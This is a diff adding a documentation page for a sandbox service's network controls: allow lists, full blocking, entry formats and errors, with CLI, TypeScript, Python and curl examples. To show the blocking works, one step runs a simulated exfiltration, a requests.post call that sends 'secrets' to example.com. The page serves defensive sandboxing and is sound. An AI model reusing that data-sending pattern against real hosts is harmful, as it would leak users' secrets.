@@ -1,0 +1,286 @@
+---
+title: "Network access"
+icon: "shield-halved"
+description: "Decide what a sandbox can reach on the internet: everything, only the sites you list, or nothing. Run untrusted or AI-generated code that can install packages but cannot send your data anywhere else."
+---
+
+By default a sandbox can reach the whole internet. It can clone repositories, install packages and call APIs,
+which is exactly what most agents need.
+
+Sometimes, though, you run code you cannot fully trust: a file a user uploaded, code a model has just written, or
+a dependency nobody has checked. If that code can reach the whole internet, it could **send whatever it finds to
+anyone**, such as environment variables, API keys or your users' files.
+
+The `network` option lets you decide what a sandbox can reach:
+
+| `network` | The sandbox can reach |
+|---|---|
+| leave it out | Everything |
+| `{"allow": ["pypi.org", "*.github.com"]}` | **Only** those names and addresses |
+| `{"block": true}` | Nothing at all |
+
+You set it when you create the sandbox. **Everything else keeps working as usual**: you can still run commands,
+read files and use the sandbox's address. Only the connections that the sandbox itself tries to make to the outside
+world are limited.
+
+## Let code install packages, and nothing else
+
+A common setup for code written by a model: it may install Python packages from PyPI, the Python package index,
+and **reach nothing else**.
+
+<Steps>
+<Step title="Create the sandbox with an allow list">
+
+<CodeGroup>
+```bash title="CLI" run
+SBX=$(fibre create --allow pypi.org,files.pythonhosted.org --lifetime 10m --label docs=network --json | jq -r .id)
+fibre get "$SBX" --json | jq .network   # {"allow": ["pypi.org", "files.pythonhosted.org"]}
+```
+
+```typescript title="TypeScript" run
+import { Sandbox } from "@fibre-dev/sdk";
+
+const sbx = await Sandbox.create({
+  network: { allow: ["pypi.org", "files.pythonhosted.org"] },
+  lifetime: 600,
+  labels: { docs: "network" },
+});
+console.log(sbx.data.network); // { allow: [ 'pypi.org', 'files.pythonhosted.org' ] }
+```
+
+```python title="Python" run
+from fibre import Sandbox
+
+sbx = Sandbox.create(network={"allow": ["pypi.org", "files.pythonhosted.org"]}, lifetime=600, labels={"docs": "network"})
+print(sbx.data["network"])  # {'allow': ['pypi.org', 'files.pythonhosted.org']}
+```
+
+```bash title="curl" run capture=SBX=.id
+curl -sS -X POST "$FIBRE_API_URL/v1/sandboxes" \
+  -H "Authorization: Bearer $FIBRE_API_KEY" -H "Content-Type: application/json" \
+  -d '{"network": {"allow": ["pypi.org", "files.pythonhosted.org"]}, "lifetime_sec": 600, "labels": {"docs": "network"}}'
+```
+</CodeGroup>
+
+<Accordion title="Response">
+```json title="response" expected
+{
+  "id": "…",
+  "status": "running",
+  "network": {
+    "allow": ["pypi.org", "files.pythonhosted.org"]
+  }
+}
+```
+</Accordion>
+
+</Step>
+<Step title="Installing from PyPI works">
+
+<CodeGroup>
+```bash title="CLI" run
+fibre exec "$SBX" -- 'python3 -m venv /work/.venv && /work/.venv/bin/pip install -q requests && echo installed'
+```
+
+```typescript title="TypeScript" run
+const install = await sbx.run("python3 -m venv /work/.venv && /work/.venv/bin/pip install -q requests && echo installed", { timeout: 300 });
+console.log(install.stdout); // installed
+```
+
+```python title="Python" run
+install = sbx.run("python3 -m venv /work/.venv && /work/.venv/bin/pip install -q requests && echo installed", timeout=300)
+print(install.stdout)  # installed
+```
+
+```bash title="curl" run capture=INSTALL=.command_id
+curl -sS -X POST "$FIBRE_API_URL/v1/sandboxes/$SBX/commands" \
+  -H "Authorization: Bearer $FIBRE_API_KEY" -H "Content-Type: application/json" \
+  -d '{"command": ["sh", "-c", "python3 -m venv /work/.venv && /work/.venv/bin/pip install -q requests && echo installed"]}'
+```
+</CodeGroup>
+
+```bash title="curl: wait for it" run
+curl -sSN "$FIBRE_API_URL/v1/sandboxes/$SBX/commands/$INSTALL/logs?follow=1" -H "Authorization: Bearer $FIBRE_API_KEY"
+```
+
+<Accordion title="Output">
+```text title="output" expected
+installed
+```
+</Accordion>
+
+</Step>
+<Step title="Anything else is refused">
+
+Now the code tries to send data to another server. The connection is refused, and nothing leaves the sandbox:
+
+<CodeGroup>
+```bash title="CLI" run
+fibre exec "$SBX" -- "/work/.venv/bin/python -c \"import requests; requests.post('https://example.com', data='secrets', timeout=10)\" 2>&1 | tail -n 1 || true"
+# requests.exceptions.ConnectionError: …
+```
+
+```typescript title="TypeScript" run
+const leak = await sbx.run(
+  `/work/.venv/bin/python -c "import requests; requests.post('https://example.com', data='secrets', timeout=10)" 2>&1 | tail -n 1 || true`,
+);
+console.log(leak.stdout); // requests.exceptions.ConnectionError: …
+```
+
+```python title="Python" run
+leak = sbx.run(
+    "/work/.venv/bin/python -c \"import requests; requests.post('https://example.com', data='secrets', timeout=10)\" 2>&1 | tail -n 1 || true"
+)
+print(leak.stdout)  # requests.exceptions.ConnectionError: …
+```
+
+```bash title="curl" run
+curl -sS -X POST "$FIBRE_API_URL/v1/sandboxes/$SBX/exec" \
+  -H "Authorization: Bearer $FIBRE_API_KEY" -H "Content-Type: application/json" \
+  -d '{"command": ["sh", "-c", "curl -sS -m 10 https://example.com > /dev/null && echo reached || echo refused"]}'
+```
+</CodeGroup>
+
+<Accordion title="Response">
+```json title="response" expected
+{
+  "exit_code": 0,
+  "stdout": "refused\n"
+}
+```
+</Accordion>
+
+</Step>
+</Steps>
+
+## What an allow list can hold
+
+An allow list can hold up to 200 entries, of four kinds:
+
+| Entry | Matches | Example |
+|---|---|---|
+| A name | That name exactly | `api.openai.com` |
+| `*.` and a name | Every name under it, not the name itself | `*.githubusercontent.com` |
+| An IPv4 address | That address | `203.0.113.10` |
+| A CIDR range | Every address in it | `203.0.113.0/24` |
+
+These lists come up often:
+
+| To | Allow |
+|---|---|
+| Install Python packages | `pypi.org`, `files.pythonhosted.org` |
+| Install npm packages | `registry.npmjs.org` |
+| Clone from GitHub | `github.com`, `*.githubusercontent.com` |
+| Call a model API | the provider's API host, such as `api.anthropic.com` or `api.openai.com` |
+
+<Tip>
+**Start with a short list and add to it only when needed.** Run the job once. If it fails because it could not
+reach a host, the error names that host. Add it only if the code really needs it.
+</Tip>
+
+## No network at all
+
+Some code needs no network at all: a calculation, a parser for user input, a data transformation. For that kind of
+work, cut the network off completely with `{"block": true}`:
+
+<CodeGroup>
+```bash title="CLI" run
+SEALED=$(fibre create --no-network --lifetime 5m --label docs=network --json | jq -r .id)
+fibre exec "$SEALED" -- 'curl -sS -m 5 https://pypi.org > /dev/null && echo reached || echo no network'   # no network
+fibre exec "$SEALED" -- python3 -c 'print(sum(i * i for i in range(10**6)))'   # 333332833333500000
+fibre delete "$SEALED"
+```
+
+```typescript title="TypeScript" run
+const sealed = await Sandbox.create({ network: { block: true }, lifetime: 300, labels: { docs: "network" } });
+const tryIt = await sealed.run("curl -sS -m 5 https://pypi.org > /dev/null && echo reached || echo no network");
+console.log(tryIt.stdout); // no network
+const math = await sealed.run(["python3", "-c", "print(sum(i * i for i in range(10**6)))"]);
+console.log(math.stdout); // 333332833333500000
+await sealed.delete();
+```
+
+```python title="Python" run
+sealed = Sandbox.create(network={"block": True}, lifetime=300, labels={"docs": "network"})
+try_it = sealed.run("curl -sS -m 5 https://pypi.org > /dev/null && echo reached || echo no network")
+print(try_it.stdout)  # no network
+math = sealed.run(["python3", "-c", "print(sum(i * i for i in range(10**6)))"])
+print(math.stdout)  # 333332833333500000
+sealed.delete()
+```
+
+```bash title="curl" run capture=SEALED=.id
+curl -sS -X POST "$FIBRE_API_URL/v1/sandboxes" \
+  -H "Authorization: Bearer $FIBRE_API_KEY" -H "Content-Type: application/json" \
+  -d '{"network": {"block": true}, "lifetime_sec": 300, "labels": {"docs": "network"}}'
+```
+</CodeGroup>
+
+```bash title="curl: try to reach out" run
+curl -sS -X POST "$FIBRE_API_URL/v1/sandboxes/$SEALED/exec" \
+  -H "Authorization: Bearer $FIBRE_API_KEY" -H "Content-Type: application/json" \
+  -d '{"command": ["sh", "-c", "curl -sS -m 5 https://pypi.org > /dev/null && echo reached || echo no network"]}'
+curl -sS -o /dev/null -X DELETE "$FIBRE_API_URL/v1/sandboxes/$SEALED" -H "Authorization: Bearer $FIBRE_API_KEY"
+```
+
+<Accordion title="Response">
+```json title="response" expected
+{
+  "exit_code": 0,
+  "stdout": "no network\n"
+}
+```
+</Accordion>
+
+**You can still do everything from the outside**: put files in, run commands and read the results. The sandbox
+simply cannot open any connection of its own.
+
+## Good to know
+
+A few rules about how network settings work:
+
+| | |
+|---|---|
+| When | Set at create. To change it, create a new sandbox (a [snapshot](/setup/snapshots) makes that instant) |
+| Direction | Limits connections **from** the sandbox. Calls you make to it, and visitors to its `url`, work as usual |
+| Names | Matched as the code asks for them; the addresses behind an allowed name are allowed |
+| Default | No `network`: the whole internet |
+
+## Errors
+
+An invalid `network` setting is refused when you create the sandbox:
+
+| Status | Code | When |
+|---|---|---|
+| 400 | `validation_failed` | Both `allow` and `block`, or an entry that is not a name, `*.name`, IPv4 address or CIDR |
+
+## Clean up
+
+<CodeGroup>
+```bash title="CLI" run
+fibre delete "$SBX"
+```
+
+```typescript title="TypeScript" run
+await sbx.delete();
+```
+
+```python title="Python" run
+sbx.delete()
+```
+
+```bash title="curl" run
+curl -sS -X DELETE "$FIBRE_API_URL/v1/sandboxes/$SBX" -H "Authorization: Bearer $FIBRE_API_KEY"
+```
+</CodeGroup>
+
+## Related
+
+<CardGroup cols={2}>
+  <Card title="Security and isolation" icon="lock" href="/production/security">
+    What keeps each sandbox separate from the others.
+  </Card>
+  <Card title="API keys" icon="key" href="/get-started/api-keys">
+    A key that can only reach one sandbox.
+  </Card>
+</CardGroup>
